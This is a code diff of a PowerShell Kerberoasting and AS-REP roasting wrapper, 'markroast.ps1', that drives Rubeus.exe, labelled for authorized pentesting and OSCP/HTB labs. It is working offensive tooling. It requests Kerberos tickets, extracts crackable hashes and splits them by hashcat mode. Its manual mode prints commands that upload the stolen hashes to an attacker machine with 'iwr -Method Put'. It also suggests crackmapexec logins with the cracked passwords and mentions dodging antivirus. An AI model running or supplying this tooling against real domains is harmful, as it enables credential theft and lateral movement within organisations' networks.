@@ -1,10 +1,11 @@
 <#
-    markroast.ps1  --  Kerberoasting wizard, clean output on top of real Rubeus.exe
-    Windows sibling of markkatz / markpeas-win. Does NOT reimplement TGS ticket
-    request/extraction -- it drives the real Rubeus.exe engine (GhostPack) and
-    reformats its output: splits RC4 vs AES hashes into separate hashcat-mode
-    files (mixing them in one file silently wastes a cracking run), ranks
-    accounts by crackability, and optionally auto-cracks.
+    markroast.ps1  --  Kerberoasting + AS-REP roasting wizard, clean output on
+    top of real Rubeus.exe. Windows sibling of markkatz / markpeas-win. Does
+    NOT reimplement TGS ticket request/extraction -- it drives the real
+    Rubeus.exe engine (GhostPack) and reformats its output: splits RC4 vs AES
+    hashes into separate hashcat-mode files (mixing them in one file silently
+    wastes a cracking run), ranks accounts by crackability, and optionally
+    auto-cracks.
 
         Authorized security testing / OSCP / HTB lab use only.
 
@@ -14,16 +15,19 @@
         powershell -ep bypass -f markroast.ps1 -Scope admin -Json out.json
         powershell -ep bypass -f markroast.ps1 -Scope user -User svc_vmwaresso
         powershell -ep bypass -f markroast.ps1 -Auto -Scope all -Wordlist rockyou.txt
+        powershell -ep bypass -f markroast.ps1 -Scope asrep              # AS-REP roast, no valid creds needed at all
+        powershell -ep bypass -f markroast.ps1 -Man                      # print the manual Rubeus/hashcat commands, run nothing
 #>
 
 [CmdletBinding()]
 param(
     [string]$RubeusPath = "",
-    [ValidateSet("stats", "all", "admin", "user")]
+    [ValidateSet("stats", "all", "admin", "user", "asrep")]
     [string]$Scope = "",
     [string]$User = "",
     [switch]$Wizard,
     [switch]$Auto,
+    [switch]$Man,
     [switch]$Exam,
     [switch]$NoColor,
     [string]$Json,
@@ -96,6 +100,44 @@ if (-not $RubeusPath -or -not (Test-Path $RubeusPath)) {
 }
 Write-Host (DIM "  engine: $RubeusPath")
 
+# =============================================================== -Man MODE ====
+# Print the literal Rubeus/hashcat commands and run nothing -- for exam
+# documentation, learning the manual technique, or a machine where the
+# wrapper itself won't run (e.g. AV flags the script content).
+if ($Man) {
+    $hashBase = if ($HashFile) { $HashFile } else { "markroast_hashes" }
+    Section "Manual Playbook (copy/paste -- nothing has been run)"
+    Write-Host ""
+    Write-Host (CYN "-- Kerberoasting (any domain user, no admin needed) --")
+    Write-Host "  $RubeusPath kerberoast /stats"
+    Write-Host "  $RubeusPath kerberoast /nowrap"
+    Write-Host "  $RubeusPath kerberoast /ldapfilter:admincount=1 /nowrap"
+    Write-Host ""
+    Write-Host (CYN "-- AS-REP roasting (no valid creds needed at all, just a username) --")
+    Write-Host "  $RubeusPath asreproast /format:hashcat /nowrap"
+    Write-Host ""
+    Write-Host (CYN "-- Split RC4/AES BEFORE cracking -- hashcat needs one mode per run --")
+    Write-Host "  #   `$krb5tgs`$23`$...   -> Kerberoast RC4,    mode 13100"
+    Write-Host "  #   `$krb5tgs`$17`$...   -> Kerberoast AES128, mode 19600"
+    Write-Host "  #   `$krb5tgs`$18`$...   -> Kerberoast AES256, mode 19700"
+    Write-Host "  #   `$krb5asrep`$23`$... -> AS-REP RC4,        mode 18200"
+    Write-Host ""
+    Write-Host (CYN "-- Transfer off-target, hashcat is almost never on a Windows box --")
+    if ($UploadUrl) {
+        Write-Host "  iwr -Method Put -InFile $hashBase.m13100.txt -Uri $UploadUrl/$hashBase.m13100.txt"
+        Write-Host "  iwr -Method Put -InFile $hashBase.m18200.txt -Uri $UploadUrl/$hashBase.m18200.txt"
+    } else {
+        Write-Host "  iwr -Method Put -InFile $hashBase.m13100.txt -Uri http://<kali-ip>:8000/upload/$hashBase.m13100.txt"
+    }
+    Write-Host ""
+    Write-Host (CYN "-- Crack, RC4 first --")
+    Write-Host "  hashcat -m 13100 $hashBase.m13100.txt /usr/share/wordlists/rockyou.txt --potfile-path roast.pot --quiet"
+    Write-Host "  hashcat -m 18200 $hashBase.m18200.txt /usr/share/wordlists/rockyou.txt --potfile-path asrep.pot --quiet"
+    Write-Host ""
+    Write-Host (DIM "  markroast -Man done. Nothing was executed.")
+    exit 0
+}
+
 # =================================================================== WIZARD ====
 if ($Wizard -or (-not $Scope -and $Interactive)) {
     Write-Host ""
@@ -104,9 +146,10 @@ if ($Wizard -or (-not $Scope -and $Interactive)) {
     Write-Host "    [2] Roast everything (all SPN accounts with a Kerberoastable user)"
     Write-Host "    [3] Roast admincount=1 accounts only (high-value targets)"
     Write-Host "    [4] Roast a single named account"
+    Write-Host "    [5] AS-REP roast -- no valid creds needed at all, just usernames"
     $choice = Read-Host "  Choice [1]"
     $Scope = switch ($choice) {
-        "2" { "all" }; "3" { "admin" }; "4" { "user" }; default { "stats" }
+        "2" { "all" }; "3" { "admin" }; "4" { "user" }; "5" { "asrep" }; default { "stats" }
     }
     if ($Scope -eq "user" -and -not $User) {
         $User = Read-Host "  SamAccountName to roast"
@@ -121,12 +164,15 @@ if ($Scope -eq "user" -and -not $User) {
 
 # ============================================================== RUN RUBEUS ====
 $rbArgs = New-Object System.Collections.Generic.List[string]
-$rbArgs.Add("kerberoast")
 switch ($Scope) {
-    "stats" { $rbArgs.Add("/stats") }
-    "admin" { $rbArgs.Add("/ldapfilter:admincount=1"); $rbArgs.Add("/nowrap") }
-    "user"  { $rbArgs.Add("/user:$User"); $rbArgs.Add("/nowrap") }
-    "all"   { $rbArgs.Add("/nowrap") }
+    "stats" { $rbArgs.Add("kerberoast"); $rbArgs.Add("/stats") }
+    "admin" { $rbArgs.Add("kerberoast"); $rbArgs.Add("/ldapfilter:admincount=1"); $rbArgs.Add("/nowrap") }
+    "user"  { $rbArgs.Add("kerberoast"); $rbArgs.Add("/user:$User"); $rbArgs.Add("/nowrap") }
+    "all"   { $rbArgs.Add("kerberoast"); $rbArgs.Add("/nowrap") }
+    "asrep" {
+        $rbArgs.Add("asreproast"); $rbArgs.Add("/format:hashcat"); $rbArgs.Add("/nowrap")
+        if ($User) { $rbArgs.Add("/user:$User") }
+    }
 }
 
 Section "Running Rubeus ($Scope)"
@@ -151,6 +197,7 @@ function Get-Field($block, $name) {
 
 $accounts = @()
 if ($Scope -ne "stats") {
+    $isAsrep = $Scope -eq "asrep"
     $blocks = [regex]::Split($raw, "(?=\[\*\]\s*SamAccountName\s*:)")
     foreach ($b in $blocks) {
         if ($b -notmatch "\[\*\]\s*SamAccountName\s*:") { continue }
@@ -158,25 +205,41 @@ if ($Scope -ne "stats") {
         $spn  = Get-Field $b "ServicePrincipalName"
         $pwdLastSet = Get-Field $b "PwdLastSet"
         $etype = Get-Field $b "Supported ETypes"
-        $hashMatch = [regex]::Match($b, "Hash\s*:\s*(\`$krb5tgs\`$[0-9]+\`$.+)")
+        # Kerberoast hashes are labelled "Hash : $krb5tgs$..."; AS-REP hashes
+        # print as a bare "$krb5asrep$..." line with no "Hash :" label, so
+        # match on the token prefix directly rather than the field name.
+        if ($isAsrep) {
+            $hashMatch = [regex]::Match($b, "(\`$krb5asrep\`$[0-9]+\`$.+)")
+        } else {
+            $hashMatch = [regex]::Match($b, "Hash\s*:\s*(\`$krb5tgs\`$[0-9]+\`$.+)")
+        }
         if (-not $sam -or -not $hashMatch.Success) { continue }
         $hash = $hashMatch.Groups[1].Value.Trim()
 
-        # hash type prefix tells us the real hashcat mode -- $krb5tgs$23$ = RC4,
-        # $krb5tgs$17$/$18$ = AES128/256. Mixing modes in one hashcat run is a
-        # silent no-op for the mismatched hashes, so track it per-account.
-        $typeMatch = [regex]::Match($hash, '^\$krb5tgs\$(\d+)\$')
+        # hash type prefix tells us the real hashcat mode. Kerberoast:
+        # $krb5tgs$23$ = RC4, $krb5tgs$17$/$18$ = AES128/256. AS-REP:
+        # $krb5asrep$23$ = RC4 (mode 18200) -- AES AS-REP isn't given a
+        # dedicated hashcat mode the way Kerberoast AES is, so those are left
+        # unmapped/flagged like any other unrecognised etype. Mixing hashcat
+        # modes in one run is a silent no-op for the mismatched hashes, so
+        # this is tracked per-account regardless of which roast type it is.
+        $typeMatch = [regex]::Match($hash, '^\$krb5(?:tgs|asrep)\$(\d+)\$')
         $etypeCode = if ($typeMatch.Success) { $typeMatch.Groups[1].Value } else { $null }
-        $hashcatMode = switch ($etypeCode) {
-            "23" { 13100 }   # RC4
-            "17" { 19600 }   # AES128
-            "18" { 19700 }   # AES256
-            default { $null }
+        $hashcatMode = if ($isAsrep) {
+            switch ($etypeCode) { "23" { 18200 }; default { $null } }
+        } else {
+            switch ($etypeCode) {
+                "23" { 13100 }   # RC4
+                "17" { 19600 }   # AES128
+                "18" { 19700 }   # AES256
+                default { $null }
+            }
         }
 
         $accounts += [pscustomobject]@{
             SamAccountName = $sam
             SPN            = $spn
+            RoastType      = if ($isAsrep) { "asrep" } else { "kerberoast" }
             PwdLastSet     = $pwdLastSet
             ETypes         = $etype
             Hash           = $hash
@@ -188,24 +251,25 @@ if ($Scope -ne "stats") {
 }
 
 # ================================================================== OUTPUT =====
+$roastLabel = if ($Scope -eq "asrep") { "AS-REP roastable" } else { "Kerberoastable" }
 if ($Scope -eq "stats") {
     Section "Kerberoastable Accounts (stats only, no tickets requested)"
     Write-Host ($raw -split "`n" | Select-Object -Skip 1 | Out-String)
 } elseif ($accounts.Count -gt 0) {
-    Section "Kerberoastable Accounts Found"
+    Section "$roastLabel Accounts Found"
     foreach ($a in $accounts) {
         $modeLabel = switch ($a.EtypeCode) {
             "23" { GRN "RC4 (fast to crack)" }
-            "17" { YEL "AES128 (slow)" }
-            "18" { YEL "AES256 (slow)" }
+            "17" { if ($isAsrep) { DIM "AES128 (no standard hashcat mode)" } else { YEL "AES128 (slow)" } }
+            "18" { if ($isAsrep) { DIM "AES256 (no standard hashcat mode)" } else { YEL "AES256 (slow)" } }
             default { DIM "unknown etype" }
         }
         Write-Host "  $(GRN $a.SamAccountName)  $modeLabel"
-        Write-Host "    spn         : $($a.SPN)"
+        if ($a.SPN) { Write-Host "    spn         : $($a.SPN)" }
         if (-not $Exam) { Write-Host "    pwd last set: $($a.PwdLastSet)" }
     }
 } else {
-    Write-Host (DIM "  No Kerberoastable accounts recovered for this scope.")
+    Write-Host (DIM "  No $roastLabel accounts recovered for this scope.")
 }
 
 # --------------------------------------------------------- hash file export ---
@@ -294,34 +358,43 @@ if ($Json) {
 # ============================================================ RANKED SUMMARY ===
 if ($Scope -ne "stats") {
     Section "Summary - Ranked Next Steps"
-    Write-Host "  $($accounts.Count) Kerberoastable account(s) found."
+    Write-Host "  $($accounts.Count) $roastLabel account(s) found."
     if ($accounts.Count -eq 0) {
         Write-Host (DIM "  Raw Rubeus output follows in case parsing missed a non-standard format:")
         Write-Host (DIM ($raw -split "`n" | Select-Object -First 30 | Out-String))
     } else {
-        $rc4 = $accounts | Where-Object EtypeCode -eq "23"
-        $aes = $accounts | Where-Object { $_.EtypeCode -in @("17", "18") }
+        # Driven by the already-computed per-account HashcatMode, not
+        # re-derived from EtypeCode -- AS-REP RC4 (mode 18200) and Kerberoast
+        # RC4 (mode 13100) share EtypeCode "23" but need different hashcat
+        # commands, so re-deriving from EtypeCode alone would print the wrong
+        # mode number for AS-REP accounts.
+        $fast = $accounts | Where-Object { $_.HashcatMode -in @(13100, 18200) }
+        $slow = $accounts | Where-Object { $_.HashcatMode -in @(19600, 19700) }
+        $unmapped = $accounts | Where-Object { -not $_.HashcatMode }
 
-        if ($rc4) {
-            Write-Host (RED "  RC4 accounts -- crack these first, orders of magnitude faster than AES:")
-            foreach ($a in $rc4) {
+        if ($fast) {
+            Write-Host (RED "  Fast to crack (RC4) -- start here:")
+            foreach ($a in $fast) {
                 $pw = $cracked[$a.Hash]
                 Write-Host "    * $($a.SamAccountName)$(if ($pw) { "  $(GRN "cracked -> $pw")" })"
                 if ($pw) {
                     Write-Host "      $(DIM "-> crackmapexec smb <targets> -u $($a.SamAccountName) -p '$pw'")"
                 } else {
-                    Write-Host "      $(DIM "-> hashcat -m 13100 $($modeFiles['13100']) <wordlist>")"
+                    Write-Host "      $(DIM "-> hashcat -m $($a.HashcatMode) $($modeFiles["$($a.HashcatMode)"]) <wordlist>")"
                 }
             }
         }
-        if ($aes) {
-            Write-Host (YEL "  AES accounts -- crack only if RC4 targets fail; budget real GPU time:")
-            foreach ($a in $aes) {
+        if ($slow) {
+            Write-Host (YEL "  Slow to crack (AES) -- try only if the fast ones fail; budget real GPU time:")
+            foreach ($a in $slow) {
                 $pw = $cracked[$a.Hash]
-                $mode = if ($a.EtypeCode -eq "18") { 19700 } else { 19600 }
                 Write-Host "    * $($a.SamAccountName)$(if ($pw) { "  $(GRN "cracked -> $pw")" })"
-                if (-not $pw) { Write-Host "      $(DIM "-> hashcat -m $mode $($modeFiles["$mode"]) <wordlist>")" }
+                if (-not $pw) { Write-Host "      $(DIM "-> hashcat -m $($a.HashcatMode) $($modeFiles["$($a.HashcatMode)"]) <wordlist>")" }
             }
+        }
+        if ($unmapped) {
+            Write-Host (DIM "  No standard hashcat mode for these (unrecognised or unsupported etype) -- check manually:")
+            foreach ($a in $unmapped) { Write-Host "    * $($a.SamAccountName)  ($($a.ETypes))" }
         }
     }
 }
